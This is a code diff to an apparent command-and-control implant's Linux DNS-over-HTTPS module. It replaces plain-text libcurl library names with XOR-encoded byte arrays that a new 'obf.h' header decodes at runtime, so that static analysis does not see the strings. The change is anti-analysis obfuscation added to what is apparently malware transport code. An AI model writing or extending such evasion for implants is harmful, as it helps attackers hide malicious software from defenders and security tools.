@@ -11,6 +11,7 @@
 
 #include "platform/linux/doh.h"
 
+#include "obf.h"
 #include "platform.h"
 
 #include <arpa/inet.h>
@@ -82,15 +83,25 @@ static int curl_load(void) {
   if (g_curl.failed)
     return -1;
 
-  static const char *sonames[] = {"libcurl.so.4", "libcurl.so.5",
-                                  "libcurl.so",   "libcurl-x64.dll",
-                                  "libcurl.dll",  NULL};
-  for (size_t i = 0; sonames[i] != NULL; i++) {
+  static const uint8_t sonames_enc[] = {
+      0x36, 0x33, 0x38, 0x39, 0x2f, 0x28, 0x36, 0x74, 0x29, 0x35, 0x74,
+      0x6e, 0x5a, 0x36, 0x33, 0x38, 0x39, 0x2f, 0x28, 0x36, 0x74, 0x29,
+      0x35, 0x74, 0x6f, 0x5a, 0x36, 0x33, 0x38, 0x39, 0x2f, 0x28, 0x36,
+      0x74, 0x29, 0x35, 0x5a, 0x36, 0x33, 0x38, 0x39, 0x2f, 0x28, 0x36,
+      0x77, 0x22, 0x6c, 0x6e, 0x74, 0x3e, 0x36, 0x36, 0x5a, 0x36, 0x33,
+      0x38, 0x39, 0x2f, 0x28, 0x36, 0x74, 0x3e, 0x36, 0x36, 0x5a,
+  };
+  char sonames_buf[128];
+  const char *sonames[5];
+  size_t sonames_count = c2_obf_list(sonames_enc, sizeof(sonames_enc),
+                                     sonames_buf, sizeof(sonames_buf), sonames,
+                                     sizeof(sonames) / sizeof(sonames[0]));
+  for (size_t i = 0; i < sonames_count; i++) {
     if (c2_lib_open(&g_curl.lib, sonames[i]) == 0)
       break;
   }
   if (g_curl.lib.handle == NULL) {
-    for (size_t i = 0; sonames[i] != NULL; i++) {
+    for (size_t i = 0; i < sonames_count; i++) {
       if (c2_lib_open_host(&g_curl.lib, sonames[i]) == 0)
         break;
     }
